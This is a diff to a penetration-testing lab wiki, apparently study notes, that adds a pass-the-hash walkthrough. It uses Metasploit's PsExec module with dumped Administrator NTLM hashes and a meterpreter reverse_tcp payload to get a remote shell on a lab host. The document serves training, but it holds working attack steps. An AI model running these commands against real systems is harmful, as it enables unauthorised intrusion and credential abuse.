@@ -45,3 +45,28 @@ Once injected, it would connect to the attacker machine (192.168.1.30:1337) list
 ![](https://github.com/btforensics/GPENBuddyT/blob/main/wiki_images/CVE-2017-0213.PNG)
 
 ## 4.3 Defense Evasion
+
+**T1550: Use Alternate Authentication Material: Pass the Hash.** The “exploit/windows/smb/PsExec” module of Metasploit has been utilized to emulate the pass-the-hash technique. 
+
+For this scenario, the Administrator NTLM password hashes acquired through hashdump were used to log in to win10-client1 (192.168.1.11) remotely. 
+![](https://github.com/btforensics/GPENBuddyT/blob/main/wiki_images/hashdump.png)
+
+In metasploit type the following
+
+`use exploit/windows/psexec`
+
+Input the following parameters
+
+`
+set rhosts 192.168.1.2 (target machine)<br>
+set SMBUser Administrator<br>
+set SMBPass <br>
+set payload windows/x64/meterpreter/reverse_tcp<br>
+set lport 1234
+`
+
+![](https://github.com/btforensics/GPENBuddyT/blob/main/wiki_images/psexec.png)
+
+Type run, meterpreter shell will be established
+![](https://github.com/btforensics/GPENBuddyT/blob/main/wiki_images/smbpsexec2.png)
+
